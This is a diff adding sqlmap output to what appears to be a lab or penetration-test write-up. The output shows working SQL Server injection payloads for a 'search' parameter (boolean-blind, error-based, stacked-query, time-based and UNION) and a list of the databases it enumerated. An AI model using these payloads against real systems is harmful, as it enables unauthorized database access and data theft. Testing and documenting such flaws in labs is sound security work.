@@ -122,6 +122,43 @@ Ill grab the request from my proxy and place it in a file
 ```python
 ❯❯❯ sqlmap -r request.txt --level=4 --risk=3 --flush-session --dbs --batch
 
+[17:59:49] [INFO] GET parameter 'search' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+GET parameter 'search' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 49 HTTP(s) requests:
+---
+Parameter: search (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: search=tents%' AND 5902=5902 AND 'eszF%'='eszF
 
+    Type: error-based
+    Title: Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)
+    Payload: search=tents%' AND 3335 IN (SELECT (CHAR(113)+CHAR(106)+CHAR(98)+CHAR(98)+CHAR(113)+(SELECT (CASE WHEN (3335=3335) THEN CHAR(49) ELSE CHAR(48) END))+CHAR(113)+CHAR(120)+CHAR(112)+CHAR(98)+CHAR(113))) AND 'VOgg%'='VOgg
+
+    Type: stacked queries
+    Title: Microsoft SQL Server/Sybase stacked queries (comment)
+    Payload: search=tents%';WAITFOR DELAY '0:0:5'--
+
+    Type: time-based blind
+    Title: Microsoft SQL Server/Sybase time-based blind (IF - comment)
+    Payload: search=tents%' WAITFOR DELAY '0:0:5'--
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 6 columns
+    Payload: search=tents%' UNION ALL SELECT NULL,NULL,NULL,NULL,CHAR(113)+CHAR(106)+CHAR(98)+CHAR(98)+CHAR(113)+CHAR(79)+CHAR(114)+CHAR(82)+CHAR(88)+CHAR(90)+CHAR(107)+CHAR(78)+CHAR(74)+CHAR(103)+CHAR(86)+CHAR(108)+CHAR(111)+CHAR(72)+CHAR(72)+CHAR(97)+CHAR(75)+CHAR(65)+CHAR(116)+CHAR(104)+CHAR(120)+CHAR(122)+CHAR(113)+CHAR(100)+CHAR(112)+CHAR(101)+CHAR(97)+CHAR(68)+CHAR(67)+CHAR(83)+CHAR(103)+CHAR(104)+CHAR(97)+CHAR(68)+CHAR(104)+CHAR(87)+CHAR(117)+CHAR(103)+CHAR(86)+CHAR(104)+CHAR(106)+CHAR(113)+CHAR(120)+CHAR(112)+CHAR(98)+CHAR(113),NULL-- GuPn
+---
+[17:59:49] [INFO] testing Microsoft SQL Server
+
+[17:59:49] [INFO] fetching database names
+available databases [5]:
+[*] GearVaultShop
+[*] master
+[*] model
+[*] msdb
+[*] tempdb
 ```
+
+It is vulnerable to SQL injection
+
+
 
